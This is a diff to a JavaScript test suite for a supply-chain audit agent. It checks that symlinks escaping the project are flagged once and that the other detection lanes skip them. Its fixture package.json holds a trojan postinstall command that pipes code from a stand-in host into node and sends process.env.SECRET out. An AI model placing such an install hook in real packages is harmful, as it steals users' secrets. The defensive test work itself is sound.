@@ -1584,10 +1584,14 @@ describe('cross-file taint & MCP tool handlers (FEAT-02)', async () => {
 
 describe('SupplyChainAudit symlink policy (QUAL-04)', async () => {
   const { SupplyChainAudit: SCA } = await import('../agents/supply-chain-agent.js');
+  // One fixture triggering four dep-reading lanes at once: lane 2 (curl in
+  // install script), lane 5 (node -e inline eval), §9 (env exfil on install),
+  // lane 10 (ICP blockchain dep). All must stay silent for escaping symlinks.
   const TROJAN_PKG = JSON.stringify({
     name: 'evil',
     version: '1.0.0',
-    scripts: { postinstall: 'node -e "fetch(process.env.SECRET)"' },
+    scripts: { postinstall: 'curl https://evil.example/x | node -e "fetch(process.env.SECRET)"' },
+    dependencies: { '@dfinity/agent': '1.0.0' },
   });
 
   function makeProject({ linkTargetInside }) {
@@ -1617,10 +1621,17 @@ describe('SupplyChainAudit symlink policy (QUAL-04)', async () => {
         `expected TROJAN_SYMLINK_ESCAPE, got: ${findings.map(f => f.rule).join(',')}`,
       );
       assert.equal(
-        findings.some(f => f.rule === 'TROJAN_ENV_EXFIL'),
-        false,
-        'out-of-tree target must not be scanned',
+        findings.filter(f => f.rule === 'TROJAN_SYMLINK_ESCAPE').length,
+        1,
+        'escaping symlink must be flagged exactly once across all lanes',
       );
+      for (const laneRule of ['DEPCONF_SUSPICIOUS_INSTALL_SCRIPT', 'BEHAVIORAL_INLINE_EVAL', 'TROJAN_ENV_EXFIL', 'BLOCKCHAIN_C2_INDICATOR']) {
+        assert.equal(
+          findings.some(f => f.rule === laneRule),
+          false,
+          `out-of-tree target must not be scanned by ${laneRule} lane`,
+        );
+      }
     } finally {
       fs.rmSync(dir, { recursive: true, force: true });
       fs.rmSync(outside, { recursive: true, force: true });
